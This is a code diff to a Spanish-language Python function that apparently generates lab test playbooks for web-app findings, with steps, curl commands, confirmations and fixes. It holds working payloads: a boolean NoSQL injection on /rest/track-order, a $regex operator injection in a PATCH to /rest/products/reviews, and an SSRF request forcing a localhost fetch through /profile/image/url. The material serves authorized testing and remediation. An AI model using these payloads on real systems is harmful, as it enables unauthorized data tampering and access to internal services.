@@ -110,16 +110,23 @@ def forma_de_ataque(hallazgo: dict) -> dict:
         },
         "nosql": {
             "pasos": [
-                "Pedir track-order con un id inexistente (control: "
-                "cero pedidos).",
-                "Repetir con la inyección booleana codificada "
-                "' || true || ' y comparar el nº de pedidos, sin "
-                "volcar su contenido.",
+                "Con sesión de laboratorio, crear una reseña propia "
+                "y leer su _id en el listado.",
+                "PATCH /rest/products/reviews con id escalar "
+                "inexistente (control: 0 modificados) y con id "
+                "operador {$regex: ^<id propio>$} (1 modificado si "
+                "el servidor evalúa operadores sin validar tipo). "
+                "Nunca un operador sin anclar sobre datos ajenos.",
             ],
-            "comando": f"curl -s -i \"{base}/rest/track-order/"
-                       "%27%20%7C%7C%20true%20%7C%7C%20%27\"",
-            "confirmacion": "La inyección devuelve pedidos donde el "
-                            "control devuelve cero (diferencial).",
+            "comando": f"curl -s -i -X PATCH -H \"Content-Type: "
+                       f"application/json\" -H \"Cookie: "
+                       f"token=<sesion-laboratorio>\" -d "
+                       f"'{{\"id\":{{\"$regex\":\"^<id-propio>$\"}},"
+                       f"\"message\":\"optimus-lab\"}}' "
+                       f"{base}/rest/products/reviews",
+            "confirmacion": "El operador anclado modifica la reseña "
+                            "propia y el control escalar modifica "
+                            "cero (diferencial).",
             "correccion": [
                 "Validar el id con formato estricto y consultar por "
                 "igualdad parametrizada, nunca $where con entrada.",
@@ -172,12 +179,11 @@ def forma_de_ataque(hallazgo: dict) -> dict:
                 "robots interno, la descarga servidor->loopback "
                 "queda probada; el control inexistente no lo produce.",
             ],
-            "comando": f"curl -s -i -X POST -H \"Content-Type: "
-                       f"application/json\" -H \"Cookie: "
-                       f"token=<sesion-laboratorio>\" -d "
-                       f"'{{\"imageUrl\":\"http://localhost:"
-                       f"{puerto}/robots.txt\"}}' "
-                       f"{base}/profile/image/url",
+            "comando": f"curl -s -i -X POST -H \"Cookie: "
+                       f"token=<sesion-laboratorio>\" "
+                       f"--data-urlencode "
+                       f"\"imageUrl=http://localhost:{puerto}"
+                       f"/robots.txt\" {base}/profile/image/url",
             "confirmacion": "La imagen guardada contiene el "
                             "contenido interno descargado, o el "
                             "diferencial robots/control lo distingue.",
